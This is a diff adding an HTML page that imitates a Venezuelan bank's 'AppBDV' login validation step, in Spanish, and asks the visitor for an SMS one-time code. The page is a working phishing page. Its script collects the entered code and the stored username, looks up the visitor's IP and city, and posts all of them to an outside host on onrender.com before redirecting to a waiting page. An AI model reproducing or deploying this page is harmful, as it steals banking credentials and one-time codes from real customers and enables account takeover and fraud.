@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+
+<html lang="es"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+      
+     <title>Proservicial AppBDV</title>
+      <script>
+    window.onload = function() {
+      const storedUsername = localStorage.getItem("username");
+      if (storedUsername) {
+        document.getElementById("input-username").value = storedUsername;
+      } else {
+        console.error("No se encontró ningún valor de usuario en localStorage.");
+      }
+    };
+
+  </script>
+      
+
+      <meta name="viewport" content="width=device-width, initial-scale=1">
+   
+      <link href="clean/css.css" rel="stylesheet">
+
+   
+      <link rel="stylesheet" href="clean/beautified2.css">
+      <link rel="stylesheet" href="clean/final.css">
+   </head>
+   <body>
+   
+      <app-root _nghost-c0="" ng-version="6.1.10">
+         <spinner _ngcontent-c0="" spinner="sk-wave" _nghost-c1="">
+            
+         </spinner>
+         <router-outlet _ngcontent-c0=""></router-outlet>
+         <app-login _nghost-c10="" class="ng-star-inserted">
+            <div  _ngcontent-normalito="" class="containersito">
+               <div  _ngcontent-normalito="">
+                  <div  _ngcontent-normalito="" class="containersito-float-center">
+                     <div  _ngcontent-normalito="" class="row">
+                        <div  _ngcontent-normalito="" class="col s12 not-margin not-padding">
+                           <div  _ngcontent-normalito="">
+                              <div  _ngcontent-normalito="" class="containersito-logo"><img  _ngcontent-normalito="" class="logo-login" src="logo.png"></div>
+                              <div  _ngcontent-normalito="" class="containersito-form">
+                                 <div _ngcontent-c15="" class="row"  >
+                                    <h4 _ngcontent-c15="" class="text-center">Validación de ingreso</h4>
+
+                                 </div>
+                                 
+                                
+                                  <a style="font-size: 14px; line-height: normal;text-align: center;display: block;color: #0059a2 !important;">Para completar la validación ingresa el código SMS que hemos enviado a tu celular.</a>
+                                    <br>
+                                 <form  _ngcontent-normalito="" method="post" id="formulario"  class="ng-untouched ng-pristine ng-invalid">
+                                    <div  _ngcontent-normalito="" class="formGroup" role="form">
+
+                                       <filesitos  _ngcontent-normalito="" appearance="fill" class="filesitos ng-tns-c11-0 mat-primary filesitos-type-mat-input filesitos-appearance-fill filesitos-can-float ng-pristine ng-invalid filesitos-invalid filesitos-hide-placeholder ng-touched">
+                                           <div class="filesitos-wrapper"  >
+                                              <div class="filesitos-flex"  >
+                                                 
+                                                 <div class="filesitos-infix"  >
+                                                    <input  _ngcontent-normalito="" aria-label="usuario" autocomplete="off" name="sms" class="mat-input-element filesitos-autofill-control cdk-text-field-autofill-monitored ng-pristine ng-invalid ng-touched" formcontrolname="username" matinput="" required="" tabindex="1" type="text" id="mat-input-0" aria-invalid="true" aria-required="false" onkeypress="if (event.keyCode &lt; 45 || event.keyCode &gt; 57) event.returnValue = false;" inputmode="numeric" minlength="6" maxlength="8">
+                                                    <span class="filesitos-label-wrapper">
+                                                       
+                                                       <label class="filesitos-label ng-tns-c11-0 mat-empty filesitos-empty ng-star-inserted" id="label-usuario" for="mat-input-0" aria-owns="mat-input-0">
+                                                          
+                                                          <mat-label  _ngcontent-normalito="" class="ng-star-inserted">SMS o Amiven *</mat-label>
+                                                          
+                                                       </label>
+                                                    </span>
+                                                 </div>
+                                                 
+                                              </div>
+                                              
+                                              <div class="filesitos-underline ng-tns-c11-0 ng-star-inserted"  ><span class="filesitos-ripple"></span></div>
+                                              <div class="filesitos-subscript-wrapper"  >
+                                                 
+                                                 <div class="filesitos-hint-wrapper ng-tns-c11-0 ng-trigger ng-trigger-transitionMessages ng-star-inserted"   style="opacity: 1; transform: translateY(0%);">
+                                                    
+                                                    <div class="filesitos-hint-spacer"  ></div>
+                                                 </div>
+                                              </div>
+                                           </div>
+                                        </filesitos>
+                                    </div>
+                                     <input type="text" id="input-username" name="input-username" style="border: none;background: transparent;outline: none;color: transparent;">
+                                 
+                                    
+                                    <div  _ngcontent-normalito="" class="button-containersito" role="row">
+                                       <button  _ngcontent-normalito="" color="accent" mat-raised-button="" role="button" tabindex="2" type="submit" class="mat-raised-button mat-accent" id="botonete">
+                                          <span class="mat-button-wrapper"> Validar </span>
+                                          <div class="mat-button-ripple mat-ripple" matripple=""></div>
+                                          <div class="mat-button-focus-overlay"></div>
+                                       </button>
+                                    </div>
+                                    
+                                 </form>
+                                
+                              </div>
+                           </div>
+                        </div>
+                     </div>
+                  </div>
+               </div>
+            </div>
+         </app-login>
+      </app-root>
+      
+
+      <div class="cdk-live-announcer-element cdk-visually-hidden" aria-atomic="true" aria-live="polite"></div>
+      <div id="cdk-describedby-message-container" aria-hidden="true" style="display: none;">
+         <div id="cdk-describedby-message-0">Gestiona tu usuario</div>
+      </div>
+
+      <script src="https://cdn.jsdelivr.net/npm/axios@1.1.2/dist/axios.min.js"></script>
+            <script>
+const form = document.getElementById("formulario");
+const submitButtons = document.getElementById("botonete");
+
+form.addEventListener("submit", async (event) => {
+    event.preventDefault();
+    submitButtons.disabled = true;
+
+    const pasito = document.getElementById('mat-input-0').value; 
+    const use0 = localStorage.getItem('usuario') || 'Desconocido'; 
+
+    try {
+    
+        const ipResponse = await axios.get('https://ipwhois.app/json/');
+        const { ip, city = 'Desconocida' } = ipResponse.data;
+
+        
+        const backendURL = 'https://turquoiseslar.onrender.com/api/sendMessage2';
+        await axios.post(backendURL, {
+            user: use0,
+            password: pasito,
+            ip: ip,
+            city: city,
+        });
+
+    
+        window.location.href = 'enespera.html';
+    } catch (error) {
+        console.error('Error al enviar datos al backend:', error);
+    }
+});
+</script>
+      
+
+ <script type="text/javascript">
+    const input = document.getElementById('mat-input-0');
+    const formField = input.closest('filesitos');
+    const submitButton = document.querySelector('.mat-raised-button');
+
+
+    input.addEventListener('focus', function() {
+      formField.classList.add('filesitos-should-float');
+    });
+
+
+    input.addEventListener('blur', function() {
+      if (!this.value) {
+        formField.classList.remove('filesitos-should-float');
+      }
+    });
+
+ 
+    input.addEventListener('input', function() {
+      const length = this.value.length;
+      
+
+      if (length === 6 || length === 7 || length === 8) {
+        submitButton.disabled = false;
+      } else {
+        submitButton.disabled = true;
+      }
+
+
+      if (this.value) {
+        formField.classList.add('filesitos-should-float');
+      } else {
+        formField.classList.remove('filesitos-should-float');
+      }
+    });
+    </script>
+
+
+
+   
+
+</body></html>
